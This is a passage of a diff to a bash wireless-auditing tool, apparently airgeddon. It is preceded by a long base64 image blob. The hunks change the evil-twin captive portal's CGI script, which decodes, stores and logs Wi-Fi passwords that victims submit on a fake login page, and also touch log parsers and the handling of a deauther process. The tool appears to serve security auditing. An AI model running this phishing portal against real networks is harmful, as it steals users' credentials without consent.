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sdpcgWc8kTsR6Oru1qr72fpERETE5IOooBNyM0YgT8HdE86fAPQ+iKzJTdn8a6RShq1OREREUSesAoqymY2ZCRLoOwSmAsAsQCoArcDBxejFEXkK98HgURV9UNR7MJDgt1vSNU+xdYmIiIjJB1EEnJ1am+jtfX66ysAsT2W6AJNVMFVUTlTFiRBMAzCmwLe1B8AWQLao6hZ4skFUH5wy9e1/WJc6J89WIyIiIiYfRI6avqR1YqKo5EQ1mOqJdwLUTFKRCVCZCDETVGUiREugUiKQ1yQqmgDkULJgdqogEIMAnvQp8JIoXn7t//YU203JwBaeNk5ERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERERETR9v8BkrqjXsl2ORQAAAAldEVYdGRhdGU6Y3JlYXRlADIwMjQtMDctMjJUMTc6MDk6MjArMDA6MDAX0wCEAAAAJXRFWHRkYXRlOm1vZGlmeQAyMDI0LTA3LTIyVDE3OjA5OjIwKzAwOjAwZo64OAAAAABJRU5ErkJggg=='
@@ -13154,7 +14450,7 @@ function prepare_captive_portal_data() {
 	fi
 }
 
-#Create captive portal files. Cgi bash scripts, css and js file
+#Create captive portal files. CGI bash scripts, CSS and JS file
 function set_captive_portal_page() {
 
 	debug_print
@@ -13303,17 +14599,37 @@ function set_captive_portal_page() {
 		echo -e '\t\t\t<center><p>'
 
 		POST_DATA=\$(cat /dev/stdin)
+		password=""
 		if [[ "\${REQUEST_METHOD}" = "POST" ]] && [[ "\${CONTENT_LENGTH}" -gt 0 ]]; then
 			POST_DATA=\${POST_DATA#*=}
-			password=\${POST_DATA//+/ }
-			password=\${password//[*&\/?<>]}
-			password=\$(printf '%b' "\${password//%/\\\x}")
-			password=\${password//[*&\/?<>]}
+			POST_DATA=\${POST_DATA%%&*}
+			for ((i=0; i < \${#POST_DATA}; i++)); do
+				character=\${POST_DATA:i:1}
+				case "\${character}" in
+					"+")
+						password+=" "
+					;;
+					"%")
+						hexadecimal=\${POST_DATA:i+1:2}
+						if [[ ! "\${hexadecimal}" =~ ^[[:xdigit:]]{2}$ ]] || [[ "\${hexadecimal}" = "00" ]]; then
+							password=""
+							break
+						fi
+						printf -v character "%b" "\\x\${hexadecimal}"
+						password+="\${character}"
+						i=\$((i + 2))
+					;;
+					*)
+						password+="\${character}"
+					;;
+				esac
+			done
+			[[ "\${password}" =~ [[:cntrl:]] ]] && password=""
 		fi
 
 		if [[ "\${#password}" -ge 8 ]] && [[ "\${#password}" -le 63 ]]; then
 			rm -rf "${tmpdir}${webdir}${currentpassfile}" > /dev/null 2>&1
-			echo "\${password}" > "${tmpdir}${webdir}${currentpassfile}"
+			printf "%s\\n" "\${password}" > "${tmpdir}${webdir}${currentpassfile}"
 			if [ "${et_portal_without_handshake:-0}" -eq 1 ]; then
 				printf '%s\\n' "\${password}" >> "${tmpdir}${webdir}${attemptsfile}"
 				printf 'Unverified submission: %s\\n' "\${password}" >> ${quoted_portal_logpath}
@@ -13324,7 +14640,7 @@ function set_captive_portal_page() {
 				echo '${et_misc_texts[${captive_portal_language},18]}'
 				et_successful=1
 			else
-				echo "\${password}" >> "${tmpdir}${webdir}${attemptsfile}"
+				printf "%s\n" "\${password}" >> "${tmpdir}${webdir}${attemptsfile}"
 				echo '${et_misc_texts[${captive_portal_language},17]}'
 				et_successful=0
 			fi
@@ -13776,6 +15092,7 @@ function parse_ettercap_log() {
 	echo ""
 	echo "BSSID: ${bssid}"
 	echo "${et_misc_texts[${language},1]}: ${channel}"
+	echo "${et_misc_texts[${language},30]}: ${target_band_id}"
 	echo "ESSID: ${essid}"
 	echo ""
 	echo "---------------"
@@ -13828,6 +15145,7 @@ function parse_bettercap_log() {
 	echo ""
 	echo "BSSID: ${bssid}"
 	echo "${et_misc_texts[${language},1]}: ${channel}"
+	echo "${et_misc_texts[${language},30]}: ${target_band_id}"
 	echo "ESSID: ${essid}"
 	echo ""
 	echo "---------------"
@@ -13887,6 +15205,15 @@ function write_et_processes() {
 	fi
 }
 
+#Restore terminal output state before drawing menus
+function restore_terminal_output() {
+
+	debug_print
+
+	stty sane > /dev/null 2>&1
+	printf '\r'
+}
+
 #Kill a given PID and all its subprocesses recursively
 function kill_pid_and_children_recursive() {
 
@@ -13904,21 +15231,27 @@ function kill_pid_and_children_recursive() {
 	process_cmd_line=$(ps -p "${parent_pid}" -o args= 2> /dev/null)
 	if [[ "${process_cmd_line}" =~ (^|[[:space:]])([^[:space:]]*/)?deauther(\.py)?([[:space:]]|$) ]]; then
 		local stopfile=""
+		local stop_deadline=$((SECONDS + 10))
+		local process_state
 		if [[ "${process_cmd_line}" =~ -stopfile[[:space:]]+([^[:space:]]+) ]]; then
 			stopfile="${BASH_REMATCH[1]}"
-			: > "${stopfile}" 2> /dev/null
+			if ! { : > "${stopfile}"; } 2> /dev/null; then
+				kill -SIGINT "${parent_pid}" &> /dev/null
+			fi
 		else
 			kill -SIGINT "${parent_pid}" &> /dev/null
 		fi
